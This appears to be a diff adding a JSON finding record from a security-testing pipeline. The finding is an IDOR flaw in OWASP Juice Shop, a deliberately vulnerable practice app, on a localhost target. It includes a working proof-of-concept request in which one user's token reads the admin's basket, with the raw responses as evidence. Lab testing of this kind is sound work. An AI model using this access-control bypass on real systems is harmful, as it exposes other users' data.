@@ -1,0 +1,17 @@
+{
+  "id": "owasp-012-finding",
+  "title": "OWASP Juice Shop: Basket IDOR (\"View Basket\")",
+  "vuln_class": "idor",
+  "target": "http://127.0.0.1:4012",
+  "component": "GET /rest/basket/{id}",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "GET http://127.0.0.1:4012/rest/basket/1 with header \"Authorization: Bearer tok_jim\" (Jim's own basket is id 2)",
+    "observed_side_effect": "IDOR CONFIRMED: Jim read the admin's basket (cross-user object access).",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Jim reads his OWN basket (id=2): expected:\n{\"status\":\"success\",\"requestedBy\":\"jim@juice-sh.op\",\"data\":{\"id\":2,\"Products\":[{\"product\":\"Apple Juice (1000ml)\",\"qty\":2}]}}\n-- Jim reads the ADMIN's basket (id=1): THE ATTACK:\n   {\"status\":\"success\",\"requestedBy\":\"jim@juice-sh.op\",\"data\":{\"id\":1,\"Products\":[{\"product\":\"OWASP Juice Shop Coupon (secret admin promo)\",\"qty\":1},{\"product\":\"Melon Bike (54% off voucher)\",\"qty\":1}]}}\n>>> IDOR CONFIRMED: Jim read the admin's basket (cross-user object access)."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
